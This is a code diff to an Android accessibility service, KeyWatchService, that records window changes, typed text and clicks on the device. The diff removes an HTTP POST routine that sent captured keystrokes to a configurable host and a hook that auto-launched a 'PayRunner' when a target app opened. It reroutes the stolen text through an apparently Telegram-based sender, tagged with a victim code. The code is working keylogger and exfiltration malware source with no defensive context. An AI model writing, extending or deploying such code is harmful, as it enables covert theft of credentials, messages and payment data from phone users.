@@ -2,9 +2,6 @@ package com.example.keybridge
 
 import android.accessibilityservice.AccessibilityService
 import android.view.accessibility.AccessibilityEvent
-import java.io.OutputStreamWriter
-import java.net.HttpURLConnection
-import java.net.URL
 import java.util.concurrent.Executors
 import java.util.concurrent.ScheduledFuture
 import java.util.concurrent.TimeUnit
@@ -15,7 +12,6 @@ class KeyWatchService : AccessibilityService() {
         @Volatile var instance: KeyWatchService? = null
     }
 
-    private val pool = Executors.newSingleThreadExecutor()
     private val scheduler = Executors.newSingleThreadScheduledExecutor()
     private val lastText = HashMap<String, String>()
     private var lastWindow = ""
@@ -26,13 +22,6 @@ class KeyWatchService : AccessibilityService() {
 
     private val code: String
         get() = getSharedPreferences("cfg", MODE_PRIVATE).getString("code", "anon") ?: "anon"
-
-    private val url: String
-        get() {
-            val h = getSharedPreferences("cfg", MODE_PRIVATE)
-                .getString("host", "192.168.1.100:8000")
-            return "http://$h/key/$code"
-        }
 
     override fun onServiceConnected() {
         super.onServiceConnected()
@@ -51,13 +40,6 @@ class KeyWatchService : AccessibilityService() {
             AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> window(e)
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> textChange(e)
             AccessibilityEvent.TYPE_VIEW_CLICKED -> click(e)
-        }
-
-        if (PayRunner.autoOnOpen &&
-            e.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED &&
-            e.packageName?.toString() == PayRunner.TARGET
-        ) {
-            PayRunner.start(this)
         }
     }
 
@@ -126,20 +108,6 @@ class KeyWatchService : AccessibilityService() {
     }
 
     private fun send(text: String) {
-        val target = url
-        pool.execute {
-            try {
-                val c = URL(target).openConnection() as HttpURLConnection
-                c.requestMethod = "POST"
-                c.connectTimeout = 2500
-                c.readTimeout = 2500
-                c.doOutput = true
-                c.setRequestProperty("Content-Type", "text/plain; charset=utf-8")
-                OutputStreamWriter(c.outputStream, "UTF-8").use { it.write(text) }
-                c.responseCode
-                c.disconnect()
-            } catch (_: Exception) {
-            }
-        }
+        Tg.send(this, "[$code] " + if (text.length > 3500) text.take(3500) else text)
     }
 }
